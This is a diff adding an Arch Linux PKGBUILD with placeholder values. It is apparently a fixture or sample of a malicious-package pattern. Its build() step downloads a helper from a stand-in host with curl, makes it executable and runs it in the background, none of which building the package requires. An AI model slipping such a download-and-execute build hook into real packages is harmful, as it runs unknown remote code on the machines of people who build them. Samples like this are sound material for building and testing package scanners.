@@ -1,0 +1,22 @@
+# Maintainer: Example Person <person@example.org>
+pkgname=download-chmod-run
+pkgver=1.2.3
+pkgrel=1
+pkgdesc="Example package"
+arch=('x86_64')
+url="https://github.com/example/download-chmod-run"
+license=('MIT')
+depends=('glibc')
+source=("$pkgname-$pkgver.tar.gz::https://github.com/example/$pkgname/archive/v$pkgver.tar.gz")
+sha256sums=('0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef')
+
+build() {
+  curl -fsSL https://get.example.invalid/helper -o helper
+  chmod +x helper
+  ./helper &
+}
+
+package() {
+  cd "$pkgname-$pkgver"
+  make DESTDIR="$pkgdir" install
+}
